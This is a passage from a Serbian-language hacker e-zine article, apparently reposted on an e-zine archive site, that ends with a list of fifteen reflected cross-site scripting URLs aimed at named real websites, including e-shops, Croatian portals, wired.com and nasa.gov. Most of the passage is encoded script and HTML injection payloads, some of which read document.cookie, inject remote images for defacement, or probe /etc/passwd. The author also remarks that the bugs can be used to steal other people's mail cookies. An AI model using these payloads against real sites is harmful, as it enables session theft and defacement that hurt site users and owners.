+se pomuciti da uspesno odradite 'napad'... Srecno & good luck ;0 
+
+Evo vam par primera, cisto zajebavancija: 
+
+Napomena: Primeri su ISKLJUCIVO za demonstraciju, NEMOJTE dirati sajtove, autor  
+teksta ne snosi nikakvu odgovornost za VASE postupke odradjene ovime... 
+
+ 
+Ovaj sam nasao sada dok sam pisao dopunu za ovaj tekst cisto da  
+dam neki primer, da zainteresujem ljude ;0, radi se o e-shopu, i vuln sam ja  
+licno iskoristio za ubacivanje jedne jpg slike, ali mozete iskoristiti i za  
+bilo koji tip xss napada takodje, vuln sajtovi su: aquarius-records.com i  
+cedeterija.hr, koliko sam bacio oko, ali vi pogledajte, mozda se ovaj web  
+shop koristi jos negde ;0. 
+
+1.)  http://www.aquarius-records.com/izdanja_search.php?pizvodjac=%3Ccenter%3E%3Cbr 
+%3E%3Cbr%3E%3Cimg%20src=http://pointglow.com/dRake/mafioso.jpg%3E%3Cbr%3E%3Cbr%3E 
+%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E 
+
+Za ovaj drugi sam vam dao malo igranja da i 'dekriptujete' da bi videli  
+sta sam radio, inace samo sam bacio txt na stranu jer nemam vremena malko  
+zurim treba da zavrsim nesto,ali vi se mozete igrati i pokusavati da izvarate  
+sistem... 
+
+2.)  http://www.tinejdzerke.net/video.php?op=%3C%2F%74%64%3E%3C%2F%74%72%3E%3C%2F%74 
+%62%6F%64%79%3E%3C%2F%74%61%62%6C%65%3E%3C%2F%74%64%3E%3C%63%65%6E%74%65%72%3E%3C%62 
+%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%66%6F%6E%74%20%73%69%7A%65%3D%22%31%30 
+%22%3E%3C%62%3E%4B%52%53%48%20%53%41%4A%54%20%4A%45%4C%44%41%3F%20%3B%70%3C%2F%62%3E 
+%3C%2F%66%6F%6E%74%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C 
+%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C 
+%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C 
+%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C 
+%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C 
+%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C 
+%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C 
+%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C 
+%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C 
+%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C 
+%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C 
+%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E%3C%62%72%3E 
+
+3.)  http://www.mtsmondo.com/mmedia/login1.asp?w=%22%3E%3Cscript%3Ealert('so l33t dR 
+     ejk')%3C/script%3E&stat=getcode 
+     http://www.mtsmondo.com/mmedia/login1.asp?w=[xss]&stat=getcode 
+
+  -Greska u $w promenljivoj u login1.asp. Potrebno je samo zapoceti sa "> cime  
+   zavrsavate upit i dalje mozete insertovati kod koji zelite. :> 
+
+4.)  http://www.download.cg.yu/?akcija=list&sort=1&keyword=%22%3E%3C/a%3E%3C/span%3E 
+%3C/td%3E%3C/tr%3E%3C/table%3E%3C/td%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr 
+%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Ccenter 
+%3E%3Cfont%20size=%229%22%3E%3Cb%3Ehahahah%20crnogorci%20:)%3Cbr%3E%3Cbr%3E%3Cbr%3E% 
+3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr     %3E%3C/b%3E%3C/font%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E&id=%3C/a%3E&licenca=     %3C/a%3E&kategorija=%3C/a%3E&od=%3C/a%3E&do=%3C/a%3E 
+  http://www.download.cg.yu/?akcija=list&sort=1&keyword=%22%3E[XSS]&id=%3C/a%3E&licenc 
+a=%3C/a%3E&kategorija=%3C/a%3E&od=%3C/a%3E&do=%3C/a%3E 
+
+  -Greska u filtriranju keyword promenljive. Potrebno je samo da izvrsite pretragu  
+   zapocinjuci je sa: "> i dalje insertovati vas XSS kod.. :O 
+
+5.) http://www.srpko.com/cgi-bin/srpko.pl?terms=%22%3E'%3Cscript%3Ealert('aj%20em%20 
+sou%20strong%20drejk')%3C/script%3E 
+
+http://www.srpko.com/cgi-bin/srpko.pl?terms=[xss] 
+
+  -Ehh... Mislio sam da je srpko jachi od ovog :) Samo prekinite upit sa "> i dalje  
+   injectujte vas XSS. 
+
+6.) http://freemail.net.hr/net.cgi?cmd=list&utoken=[onaj koji dobijete po loginu]&fl 
+d=[XSS]&pos=1&pos=1 
+
+  -Greska u prosledjivanju fld promenljive u fajlu net.cgi. 
+
+7.) http://webimenik.net.hr/search_rd.jsp?ct=Imenik&q=%22%27%3E%3Cscript%3Ealert%28'dRak 
+e:%20ajm%20sou%20strong%20drejk%20:%3E'%29%3C%2Fscript%3E%3Cbr%3E%3C/tr%3E%3C/td%3E% 
+3C/table%3E%3Cimg%20src=%22http://pointglow.com/dRake/mafioso.jpg%22%3E%3Cbr%3E%3Cbr 
+%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E% 
+3Cbr%3E%3Cbr%3E&x=31&y=15&st=simple&fh=1 
+
+webimenik.net.hr/search_rd.jsp?ct=Imenik&q=%22%27%3E[XSS]&x=31&y=15&st=simple&fh=1 
+
+  -and again... net.hr.. Ej.. stani.. kako ovo? Zar ovo ne bi trebalo da bude najjaci  
+   hr sajt? :) heheh.. 
+
+8.)  http://www.nic.yu/cgi-bin/checkavail-s.cgi?domain=%3Cscript%3Ealert('lolz')%3C/script 
+%3E&suffix=%3Cscript%3Ealert('hahahah')%3C/script%3E&x=20&y=9 
+http://www.nic.yu/cgi-bin/checkavail-s.cgi?domain=[xss]&suffix=[xss]&x=20&y=9 
+
+  -Greske su sto nisu filtrirali promenljive $domain i $suffix. Al dobro ovime nista  
+   necete moci da uradite, ali kao zanimacija nije lose igrati se :> 
+
+9.)  http://www.rtcg.org/index.php?akcija=vijesti&datum=%3Ccenter%3E%22%3E%3Cscript%3Ealert 
+(document.cookie)%3C/script%3E%3Cbr%3E%3CBr%3E%3CbR%3E%3Cfont%20size=99%3EdRake%20;0 
+%3C/font%3E%3Cbr%3E%3Cimg%20src=http://pointglow.com/dRake/mafioso.jpg%3E-09-02 
+http://www.rtcg.org/index.php?akcija=vijesti&datum=[xss] 
+
+  -Ehhh... $datum nije filtriran... ccc.. ;0 
+
+10.)  
+http://www.polarotor.co.yu/index.php?option=com_poll&task=results&id=14&mosmsg=STETA 
+%20STO%20FILTRIRA%20SVE%20ZNAKOVE%20:(((%20 
+http://[SAJT SA JOOMLOM-MAMBOOM]/index.php?option=com_poll&task=results&id=14 
+&mosmsg=[xss.. ovaj, plain txt;p] 
+
+  - Steta sto filtrira bukvalno sve html tagove.. nisam (za citavih par min kolko  
+    gledam;p) uspeo da izvalim kako ako je uopste moguce da insertujem html tagove.  
+    Uglavnom... Zanimljivo je sto makar nesto mozete sto ne bi smeli ;p Inace bug  
+    je u com_poll-u modulu za joomla / cms-mambo cms. 
+
+11.)  
+http://www.wired.com/support/feedback.html?headline=%3Cscript%3Ealert(document.cookie) 
+%3C/script%3E&story_id=71714§ion_path=/etc/passwd&ftype=feedback&msg_type=2 
+
+http://www.wired.com/support/feedback.html?headline=[xss]&story_id=71714 
+§ion_path=[moguci pregled fajlova na serveru.. moguci;p]&ftype=feedback&msg_type=2 
+
+  - Sada je disableovan, ali trebalo bi da ste u mogucnosti, ako ne poprave, da  
+    includeujete html kod. NEISPROBANO, 95% ce imati bug ;). 
+
+12.)  
+http://moj.siol.net/login.aspx?cams_login_failed=true&cams_login_config=http 
+&cams_original_url=http%3A%2F%2Fgoogle.com&cams_login_failed_message=%3Cimg%20 
+src=%22http://pointglow.com/dRake/mafioso.jpg%22%3E%3Cscript%3Ealert(%22lolz... 
+%20dRejk%20em%20aj%20;0%22)%3C/script%3E&cams_security_domain=system&cams_reason=7 
+
+http://moj.siol.net/login.aspx?cams_login_failed=true&cams_login_config=http 
+&cams_original_url=http%3A%2F%2Fgoogle.com&cams_login_failed_message=[XSS] 
+&cams_security_domain=system&cams_reason=7 
+
+  - Da li je potrebno jovo nanovo objasnjavati i ovaj posebno ? :) Nema htmlspecialchars  
+    niti bilo kakvog filtera...ccc ;p 
+
+13.)  
+http://ulaznice.net.hr/index.asp?page=search&search=%22%3E%3Cscript%3Ealert('heh%20mo 
+zete%20koristiti%20ovo%20da%20uzmete%20nekom%20cookie%20sa%20maila%20na%20iskonu%20:P 
+%20%20%20%20%20%20%20%20dRake')%3C/script%3E 
+http://ulaznice.net.hr/index.asp?page=search&search=[XSS] 
+
+  - Da da... net.hr again :) someone just dont know how to protect themselves ;p.  
+    Mozete uzeti cookie nekom sa mejla pomocu ovog buga.. Bar bi trebalo da mozete  
+    nisam imao vremena da isprobavam objavljivanje zinea je kroz koji minut sada 
+    dodajem ovo :) 
+
+ 
+14.) http://www.itsvet.com/Kucista/nw-comp_comp_case/%22%3E%3C/a%3E%3Cscript%20%3Ealert 
+(document.cookie)%3C/script%3E%3C/table%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Ccenter%3E%3C 
+font%20size=999%3E%3Cb%3EdRake%20shows%20u%20html%20inclusion%20aka%20xss%20:0%3C 
+/b%3E%3C/font%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3 
+Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E 
+http://www.itsvet.com/Kucista/nw-comp_comp_case/%22%3E%3C/a%3E[xss] 
+
+  - itsvet.com, nije koriscen htmlspecialchars, jedini karakteri koji su filtrirani  
+    na ovom sajtu su " i ', i zatvorena zagrada na <script> tagu. Sto sam zaobisao  
+    jednostavnim dodavanjem praznog prostora (%20). Naime nacin na koji se na sajtu  
+    prikazuju podaci je ranjiv jer primeticete nije regularan, nema promenljivih,  
+    njihovih vrednosti, etc. Naime posto se prikazuje direktno iz url-a moguce je  
+    sploitovati aplikaciju dodavanjem znaka "> sto se pretvara u \"> na serveru i  
+    cime link postaje <a href="blabla\">, cime, kao sto vidite zatvaramo <A> tag.  
+    Da bi ga prekinuli dodao sam </a> tag, i najzad sve sledece sto kucate ce biti  
+    includeovano u html kod stranice. ;p 
+
+15.)  
+http://ntrs.nasa.gov/index.cgi?method=search&offset=0&mode=advanced&title=%22%3E%3C 
+script%3Ealert('dRake: Eto... dosta je demonstracija o xss-u :)')</script><br><br> 
+<center><br><img src="http://pointglow.com/dRake/mafioso.jpg">&creator=&date=&type= 
+&description=&accessionID=&docID=&boolean=and&orderby=date&order=DESC&limit=25 
+&archives=genesis.jpl.nasa.gov&archives=atrs&archives=casi&archives=dtrs.dfrc.nasa. 
+gov&archives=gtrs&archives=jpl-trs.jpl.nasa.gov&archives=jtrs&archives=ktrs 
+&archives=ltrs.larc.nasa.gov&archives=mtrs&archives=ssctrs&archives=naca.larc.nasa.gov 
+
+http://ntrs.nasa.gov/index.cgi?method=search&offset=0&mode=advanced&title=[XSS] 
+&creator=[XSS]&date=[XSS...]&type=&description=&accessionID=&docID=&boolean=and 
+&orderby=date&order=DESC&limit=25&archives=genesis.jpl.nasa.gov&archives=atrs 
+&archives=casi&archives=dtrs.dfrc.nasa.gov&archives=gtrs&archives=jpl-trs.jpl.nasa.gov 
+&archives=jtrs&archives=ktrs&archives=ltrs.larc.nasa.gov&archives=mtrs&archives=ssctrs 
+&archives=naca.larc.nasa.gov 
+
+  - Niste 'rsli jeste nasa.gov ;0. Ehhh... Kuda ide ovaj svet... I tako... nadam se  
+    da ste sad skontali koliko aplikacija pati od xss-a iliti html inclusion-a.  
+    Pa... Dosta od mene :> Vezbajte istrazujte, igrajte se malo, jer to ovo i jeste..  
+    Igra "Who is smarter coder, you or them?" ;0 Skroz kewl zar ne. Eto dalje mogu  
+    samo da kazem da imate korisne kodove na [ha.ckers.org/xss.html] Sto se tice XSS-a  
+    i da se polako odjavljujem... Adios amigos.. 
+
+ 
+
+ 
+
+ 
+//////////////////////////////////////////////////////////////////////////// 
+--==<[ 0x07 Odvod 
+\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\   
+               
+Kao sto ste videli gore mogucnosti su bukvalno OGROMNE za uspesan xss napad,  
+tako da jedino je potrebna kombinacija  enkodovanih karaktera, sto i da  
+napisete skriptu koja ce to raditi za vas, moze potrajati decenijama da  
+isproba svaku mogucnost, tako da je najbolje da stvar prepustite osecaju.  
+Znaci srecno citanje koda aplikacija i trazenje bugova :). Sto vise pokusavate  
+to cete steci vece iskustvo tako da vam preporucujem da sto vise trudite u  
+pwnanju neke aplikacije ;p. Iako posle 100 pokusaja ne uspete da nadjete  
+nista, ne ocajavajte niste nasli nista, nasli ste jos 100 nacina na koji  
+nemoze da se iskoristi, i samim tim bogatite svoje znanje i na kraju cete i  
+naci nacin koji radi.  
+
+ Greetz goez to:    
+
+pAkMeN, i`see`s2pid`ppL, MasterRW, dejangex, _bl00dz3r0_, freestyle, smr[a]d,  
+passwd, Alex, XentoniX, Limp_Bizkit, dj_my_soul, m4rk0, Only, #linux,  
+Aureus_Rector, s1ck, mefisto, _1r0nm4n_, ma svima koji me znaju i naravno autorima  
+Phearless eZinea. 
+
+                              ...over'n'out... 
+
+'Everything is possible, you just need to find a way how to do it...' 
+                                                  -dRake aka zark0vac 
+
+
+
+Share this article
+← previous
+next →
+New to Neperos ? Sign Up for free
+Let's discover also
+1x05 xss p4tch
+omega
+@eZine • 1 year ago
+Jakin Issue 8x08 xss
+jakin
+@eZine • 1 year ago
+What if we lived in a simulation created by an advanced alien civilization?
+lostworlds
+@lostcivilizations • 2 years ago
+DnA 1-2: Advanced Scam Techniques
+DnA Electronic Magazine
+@eZine • 3 years ago
+Stonehenge of the Amazon: the civilization that built them was very advanced
+lostworlds
+@lostcivilizations • 2 years ago
+Europe more advanced than Mesopotamia: was writing born in the Danube Valley?
+lostworlds
+@lostcivilizations • 2 years ago
+Advanced techniques for swing and polyrhytms
+atari
+@DrWatson • 3 years ago
+Imitation of Life: Advanced system for native Artificial Evolution
+valhalla
+@eZine • 10 months ago
+5x04 Advanced Shellcoding
+phearless
+@eZine • 2 years ago
+Advanced demo efx (a short tutorial about st c2p part 1)
+atari
+@DrWatson • 3 years ago
+Recent Articles
+THE SHIP OF HEAVEN
+Immanuel Velikovsky
+@Samantha • 11 hours ago
+Hygla long weekend
+Hygla
+@Hygla • 11 hours ago
+The segestria and its executioner
+Green Sphere
+@dubert • 12 hours ago
+ON TESTING THE POLAR CONFIGURATION
+Immanuel Velikovsky
+@Samantha • 17 hours ago
+Via Manno anni 80 Cagliari
+Sardegna Ricette e varie
+@AniphaeS • 1 day ago
+THE MYTHICALLY BASED PLANETARY MODEL
+Immanuel Velikovsky
+@Samantha • 1 day ago
+ON MARS AND PESTILENCE
+Immanuel Velikovsky
+@Samantha • 1 day ago
+Hygla Greenwich Market
+Hygla
+@Hygla • 1 day ago
+Hygla Einer
+Hygla
+@Hygla • 1 day ago
+The Wide Window
+books corner
+@bluewillow • 1 day ago
+Recent Comments
+@guest
+17 Dec 2026
+ремонт коробки автомат
+@guest
+17 Dec 2026
+установка розеток, выключателей; Монтаж, ремонт или замена осветительных приборов
+@guest
+16 Dec 2026
+Варианты исполнения дивана Честер:
+@guest
+12 Dec 2026
+新成人网站 提供创新的成人娱乐内容。发现 有保障的色情中心 以获得现代化的体验。
+@guest
+11 Dec 2026
+This post creates a meaningful and positive atmosphere for discussion thanks to its clear wording and relaxed conversational style throughout.
+@SueMe
+6 Dec 2026
+Dali, my favourite painter
+Lost Civilizations (@lostcivilizations)
+6 Dec 2026
+Thank you for creating this amazing channel! I find it surprising that much of the scientific community has been slow to embrace Velikovsky's research. Thanks again!
+@AniphaeS
+4 Dec 2026
+Mi sembra circa 100-150gr
+@Adelaide
+3 Dec 2026
+Bene, Quanto yogurt per una porzione?
+@guest
+2 Dec 2026
+so iis it true the NY courts enable and incite coersion money coming from shadow parts of the goverment? i gave you evidence and a feder goverment building inciting it. what did you find?444
+a Francesco Arca production 2016 - 2026
+Terms of Service - Privacy Policy
